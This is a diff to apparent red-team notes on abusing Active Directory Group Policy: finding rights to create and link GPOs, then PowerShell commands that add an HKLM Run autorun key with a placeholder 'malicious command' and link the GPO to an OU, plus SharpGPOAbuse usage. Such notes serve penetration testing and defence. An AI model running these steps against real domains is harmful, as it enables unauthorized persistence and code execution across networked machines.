@@ -1,4 +1,4 @@
-#Enumerate targets
+# Enumerate targets
 
 ## Powerview
 
@@ -50,4 +50,35 @@ SharpGPOAbuse.exe --AddComputerScript --ScriptName StartupScript.bat --ScriptCon
 Start /b <filepath>.exe
 ```
 
+# Create a GPO
 
+## Enumerate privilges
+
+* Look for users/groups who can create new GPOs in the domain. 
+    * Create groupPolicyContainer objects
+
+
+
+
+* When a GPO is created it needs to be linked to an OU via write gPlink privileges
+
+## Create a GPO with PowerShell
+
+* If the PowerShell RSAT module is installed, can use the `New-GPO` cmdlet to create a GPO that adds a HKLM autorun key.
+
+```
+New-GPO -Name <name>
+Set-GPPrefRegistryValue -name <name of GPO> -Context Computer -Action Create -Key "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" -ValueName "Updater" -Value <malicious command to run> -Type ExpandString
+```
+
+* Example malicious command:
+
+```
+C:\Windows\System32\cmd.exe /c <malicious payload>
+```
+
+* Link the GPO
+
+```
+Get-GPO -Name <name of GPO> | New-GPLink -Target "<OU>"
+```
